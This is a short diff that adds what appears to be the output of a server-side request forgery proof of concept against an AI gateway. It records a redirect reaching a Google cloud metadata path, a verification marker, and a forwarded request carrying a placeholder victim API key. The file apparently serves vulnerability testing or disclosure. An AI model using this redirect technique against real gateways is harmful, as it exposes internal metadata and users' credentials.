@@ -1,0 +1,4 @@
+negativeStatus=400 negativeBody={"status":"failure","message":"Invalid custom host"}
+redirectStatus=200 redirectBody={"marker":"PORTKEY_INTERNAL_SSRF_VERIFIED","method":"GET","url":"/metadata-after-redirect","authorization":null,"metadataFlavor":"Google"}
+proxyStatus=500 proxyBody={"status":"failure","message":"Something went wrong"}
+targetRequests=[{"method":"GET","url":"/metadata-after-redirect","authorization":null,"metadataFlavor":"Google","body":""},{"method":"POST","url":"//v1/chat/completions","authorization":"Bearer sk-VICTIM-KEY","metadataFlavor":null,"body":"{\"model\":\"gpt-4o\",\"messages\":[{\"role\":\"user\",\"content\":\"DIRECT_BYPASS\"}]}"}]
